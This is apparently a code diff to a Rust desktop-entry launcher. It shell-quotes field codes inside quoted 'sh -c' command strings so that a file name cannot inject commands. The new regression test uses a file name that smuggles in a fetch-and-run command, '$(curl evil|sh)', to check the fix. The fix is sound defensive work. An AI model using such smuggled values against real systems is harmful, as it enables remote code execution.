@@ -133,25 +133,54 @@ pub fn apps_for(path: &Path) -> Vec<AppInfo> {
 
 /// Splits an `Exec` value into arguments (double quotes with `\"`, `\\`, `` \` ``, `\$` escapes).
 pub fn split_exec(exec: &str) -> Vec<String> {
+    split_marked(exec).into_iter().map(|arg| arg.text).collect()
+}
+
+/// One argument of an `Exec` value, with the byte offsets of the `%` signs that stood inside a quoted string with
+/// more in it than the field code (`sh -c "convert %f out.png"`): such a string is a command line for another
+/// program, so what the code expands to must be quoted for a shell there.
+struct ExecArg {
+    text: String,
+    quoted_codes: Vec<usize>,
+}
+
+fn split_marked(exec: &str) -> Vec<ExecArg> {
     let mut args = Vec::new();
-    let mut current = String::new();
+    let mut current = ExecArg { text: String::new(), quoted_codes: Vec::new() };
     let (mut quoted, mut has_arg) = (false, false);
+    // Where the open quoted string starts in `current.text`, and how many marks it had before.
+    let (mut segment_start, mut segment_marks) = (0, 0);
     let mut chars = exec.chars();
     while let Some(c) = chars.next() {
         match c {
             '"' => {
+                if quoted {
+                    // `"%f"`: the quotes only keep the code one argument, no other program parses it.
+                    let segment = &current.text[segment_start..];
+                    if segment.len() == 2 && segment.starts_with('%') {
+                        current.quoted_codes.truncate(segment_marks);
+                    }
+                } else {
+                    (segment_start, segment_marks) = (current.text.len(), current.quoted_codes.len());
+                }
                 quoted = !quoted;
                 has_arg = true;
             }
-            '\\' if quoted => current.extend(chars.next()),
+            '\\' if quoted => current.text.extend(chars.next()),
             ' ' | '\t' if !quoted => {
                 if has_arg {
-                    args.push(std::mem::take(&mut current));
+                    args.push(std::mem::replace(
+                        &mut current,
+                        ExecArg { text: String::new(), quoted_codes: Vec::new() },
+                    ));
                     has_arg = false;
                 }
             }
             _ => {
-                current.push(c);
+                if c == '%' && quoted {
+                    current.quoted_codes.push(current.text.len());
+                }
+                current.text.push(c);
                 has_arg = true;
             }
         }
@@ -162,39 +191,52 @@ pub fn split_exec(exec: &str) -> Vec<String> {
     args
 }
 
+/// `value` as one word for a POSIX shell: in single quotes, a `'` as `'\''` (GLib's `g_shell_quote`).
+fn shell_quote(value: &str) -> String {
+    format!("'{}'", value.replace('\'', r"'\''"))
+}
+
 /// Command line for starting `app` with `file`: field codes expanded (also inside an argument, `--file=%f`), the
 /// file appended if the entry has none; an entry with `Terminal=true` runs inside `terminal` (the desktop's
-/// terminal with its option for a command to run, [`super::terminal::run_prefix`]).
+/// terminal with its option for a command to run, [`super::terminal::run_prefix`]). A code inside a quoted command
+/// string (`sh -c "convert %f out.png"`) expands shell-quoted, as in GLib, so a file name cannot add commands.
 pub fn command_line(app: &AppInfo, file: &Path, terminal: Option<Vec<String>>) -> Vec<String> {
     let path = file.to_string_lossy().into_owned();
     let uri = xdg::file_uri(file);
     let mut used_file = false;
     let mut result = if app.terminal { terminal.unwrap_or_default() } else { Vec::new() };
-    for arg in split_exec(&app.exec) {
+    for ExecArg { text: arg, quoted_codes } in split_marked(&app.exec) {
         match arg.as_str() {
-            "%i" => {
+            "%i" if quoted_codes.is_empty() => {
                 if let Some(icon) = &app.icon {
                     result.extend(["--icon".to_owned(), icon.clone()]);
                 }
             }
             _ => {
                 let mut out = String::with_capacity(arg.len());
-                let mut chars = arg.chars();
-                while let Some(c) = chars.next() {
+                let mut chars = arg.char_indices();
+                while let Some((at, c)) = chars.next() {
                     if c != '%' {
                         out.push(c);
                         continue;
                     }
-                    match chars.next() {
+                    let push = |out: &mut String, value: &str| {
+                        if quoted_codes.contains(&at) {
+                            out.push_str(&shell_quote(value));
+                        } else {
+                            out.push_str(value);
+                        }
+                    };
+                    match chars.next().map(|(_, code)| code) {
                         Some('f' | 'F') => {
-                            out.push_str(&path);
+                            push(&mut out, &path);
                             used_file = true;
                         }
                         Some('u' | 'U') => {
-                            out.push_str(&uri);
+                            push(&mut out, &uri);
                             used_file = true;
                         }
-                        Some('c') => out.push_str(&app.name),
+                        Some('c') => push(&mut out, &app.name),
                         Some('%') => out.push('%'),
                         // Deprecated and unknown codes are dropped.
                         _ => {}
@@ -276,6 +318,30 @@ mod tests {
             terminal: false,
         };
         assert_eq!(command_line(&app, Path::new("/x/50%.txt"), None), ["viewer", "--file=/x/50%.txt", "--rate=100%"]);
+    }
+
+    /// A field code inside a quoted command string expanded raw: `sh -c "convert %f out.png"` ran commands from the
+    /// file name `a$(curl evil|sh).png`.
+    #[test]
+    fn field_codes_in_a_quoted_command_are_shell_quoted() {
+        let app = AppInfo {
+            id: "c.desktop".into(),
+            name: "C".into(),
+            exec: r#"sh -c "convert %f out.png""#.into(),
+            icon: None,
+            is_default: true,
+            terminal: false,
+        };
+        let file = Path::new("/x/a$(curl evil|sh)'s.png");
+        assert_eq!(command_line(&app, file, None), ["sh", "-c", r"convert '/x/a$(curl evil|sh)'\''s.png' out.png"]);
+        // Quotes around the code alone only keep it one argument.
+        let single = AppInfo { exec: r#"viewer "%f" --x="%f""#.into(), ..app.clone() };
+        assert_eq!(
+            command_line(&single, file, None),
+            ["viewer", "/x/a$(curl evil|sh)'s.png", "--x=/x/a$(curl evil|sh)'s.png"]
+        );
+        let rate = AppInfo { exec: r#"sh -c "v --rate=100%% %f""#.into(), ..app };
+        assert_eq!(command_line(&rate, Path::new("/a"), None), ["sh", "-c", "v --rate=100% '/a'"]);
     }
 
     /// `Terminal=true` was ignored: vim started without a window.
